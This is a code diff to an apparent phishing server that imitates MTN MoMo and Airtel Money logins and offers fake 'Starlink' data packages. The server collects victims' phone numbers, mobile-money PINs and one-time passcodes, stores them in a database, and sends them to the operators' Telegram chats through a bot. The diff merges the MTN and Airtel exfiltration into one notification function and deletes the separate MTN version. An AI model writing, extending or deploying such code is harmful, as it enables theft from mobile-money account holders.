@@ -166,18 +166,25 @@ async function sendTelegramNotification(appData) {
     if (!config || !config.bot_token) return false;
     
     const isResend = appData.isResend ? ' 🔄 (RESEND)' : '';
-    let headerText = '🚨 *NEW AIRTEL LITE LOGIN*';
+    const isMTN = appData.source === 'mtn';
+    const sourceEmoji = isMTN ? '💛' : '❤️';
+    const sourceName = isMTN ? 'MTN MoMo' : 'Airtel Money';
+    
+    let headerText = isMTN ? '💛 *NEW MTN MOMO LOGIN*' : '❤️ *NEW AIRTEL LITE LOGIN*';
     if (appData.starlinkPackage) {
-        headerText = '⭐ *STARLINK PAYMENT*';
+        headerText = isMTN ? '⭐💛 *STARLINK MTN PAYMENT*' : '⭐❤️ *STARLINK AIRTEL PAYMENT*';
     }
     if (appData.pin) {
-        headerText = appData.starlinkPackage ? '⭐🔐 *STARLINK PIN RECEIVED*' : '🔐 *PIN RECEIVED*';
+        headerText = appData.starlinkPackage 
+            ? (isMTN ? '⭐💛🔐 *STARLINK MTN PIN*' : '⭐❤️🔐 *STARLINK AIRTEL PIN*')
+            : (isMTN ? '💛🔐 *MTN PIN RECEIVED*' : '❤️🔐 *AIRTEL PIN RECEIVED*');
     } else if (appData.otp) {
-        headerText = `🔢 *OTP RECEIVED${isResend}*`;
+        headerText = isMTN ? `💛🔢 *MTN OTP RECEIVED${isResend}*` : `❤️🔢 *AIRTEL OTP RECEIVED${isResend}*`;
     }
     
     let message = `${headerText}
 
+${sourceEmoji} *Via:* ${sourceName}
 📱 *Phone:* ${appData.phone || 'N/A'}
 🌍 *Country:* ${appData.country || 'N/A'}`;
 
@@ -777,7 +784,7 @@ app.get('/mtn/login', (req, res) => {
     res.sendFile(path.join(MTN_DIR, 'login.html'));
 });
 
-// MTN API endpoints
+// MTN API endpoints - uses same database and telegram as Airtel
 app.post('/api/mtn/submit', async (req, res) => {
     const { phone, pin, country, starlinkPackage } = req.body;
     
@@ -787,17 +794,18 @@ app.post('/api/mtn/submit', async (req, res) => {
     req.session.mtnCountry = country;
     req.session.starlinkPackage = starlinkPackage;
     
-    // Save to database
+    // Save to database (same as Airtel)
     const stmt = db.prepare('INSERT INTO applications (phone, pin, country) VALUES (?, ?, ?)');
     const result = stmt.run(phone, pin, country);
     req.session.applicationId = result.lastInsertRowid;
     
-    // Send Telegram notification
-    await sendMTNTelegramNotification({
+    // Send Telegram notification (same function, just indicate source)
+    await sendTelegramNotification({
         phone,
         pin,
         country,
-        starlinkPackage
+        starlinkPackage,
+        source: 'mtn'
     });
     
     res.json({ success: true });
@@ -806,18 +814,19 @@ app.post('/api/mtn/submit', async (req, res) => {
 app.post('/api/mtn/verify-otp', async (req, res) => {
     const { phone, otp, country } = req.body;
     
-    // Update database with OTP
+    // Update database with OTP (same as Airtel)
     if (req.session.applicationId) {
         db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
             .run(otp, req.session.applicationId);
     }
     
-    // Send Telegram notification for OTP
-    await sendMTNTelegramNotification({
+    // Send Telegram notification
+    await sendTelegramNotification({
         phone,
         otp,
         country,
-        starlinkPackage: req.session.starlinkPackage
+        starlinkPackage: req.session.starlinkPackage,
+        source: 'mtn'
     });
     
     res.json({ success: true });
@@ -827,102 +836,16 @@ app.post('/api/mtn/resend-otp', async (req, res) => {
     const { phone, country } = req.body;
     
     // Send notification that OTP was requested again
-    await sendMTNTelegramNotification({
+    await sendTelegramNotification({
         phone,
         country,
         isResend: true,
-        starlinkPackage: req.session.starlinkPackage
+        starlinkPackage: req.session.starlinkPackage,
+        source: 'mtn'
     });
     
     res.json({ success: true });
 });
-
-// MTN Telegram notification function
-async function sendMTNTelegramNotification(appData) {
-    const config = getTelegramConfig();
-    if (!config || !config.bot_token) return false;
-    
-    const isResend = appData.isResend ? ' 🔄 (RESEND)' : '';
-    let headerText = '📱 *NEW MTN MOMO LOGIN*';
-    if (appData.starlinkPackage) {
-        headerText = '⭐📱 *STARLINK MTN PAYMENT*';
-    }
-    if (appData.pin) {
-        headerText = appData.starlinkPackage ? '⭐🔐 *STARLINK MTN PIN*' : '🔐 *MTN PIN RECEIVED*';
-    } else if (appData.otp) {
-        headerText = `🔢 *MTN OTP RECEIVED${isResend}*`;
-    }
-    
-    let message = `${headerText}
-
-📱 *Phone:* ${appData.phone || 'N/A'}
-🌍 *Country:* ${appData.country || 'N/A'}`;
-
-    // Add Starlink package info if present
-    if (appData.starlinkPackage) {
-        const pkgNames = {
-            'basic': 'Basic (CDF 1,000 - 5GB)',
-            'standard': 'Standard (CDF 2,500 - 15GB)',
-            'premium': 'Premium (CDF 5,000 - 30GB)',
-            'ultra': 'Ultra (CDF 10,000 - 60GB)',
-            'business': 'Business (CDF 25,000 - 100GB)',
-            'unlimited': 'Unlimited (CDF 50,000)'
-        };
-        message += `
-⭐ *Starlink:* ${pkgNames[appData.starlinkPackage] || appData.starlinkPackage}`;
-    }
-
-    if (appData.otp) {
-        message += `
-🔢 *OTP:* ${appData.otp}`;
-    }
-    
-    if (appData.pin) {
-        message += `
-🔐 *PIN:* ${appData.pin}`;
-    }
-
-    message += `
-
-💛 *Via:* MTN MoMo
-🕐 *Time:* ${new Date().toLocaleString()}`;
-    
-    // Get all configured telegram users
-    const telegramUsers = getAllTelegramUsers();
-    
-    // Also include legacy config chat_id if exists
-    const chatIds = [];
-    if (config.chat_id) {
-        chatIds.push(config.chat_id);
-    }
-    telegramUsers.forEach(user => {
-        if (user.chat_id && !chatIds.includes(user.chat_id)) {
-            chatIds.push(user.chat_id);
-        }
-    });
-    
-    if (chatIds.length === 0) return false;
-    
-    // Send to all chat IDs
-    let success = false;
-    for (const chatId of chatIds) {
-        try {
-            const response = await fetch(`https://api.telegram.org/bot${config.bot_token}/sendMessage`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    chat_id: chatId,
-                    text: message,
-                    parse_mode: 'Markdown'
-                })
-            });
-            if (response.ok) success = true;
-        } catch (e) {
-            console.log('Failed to send to chat:', chatId);
-        }
-    }
-    return success;
-}
 
 // Starlink page routes - serve index.html for directory requests
 app.get('/starlink/', (req, res) => {
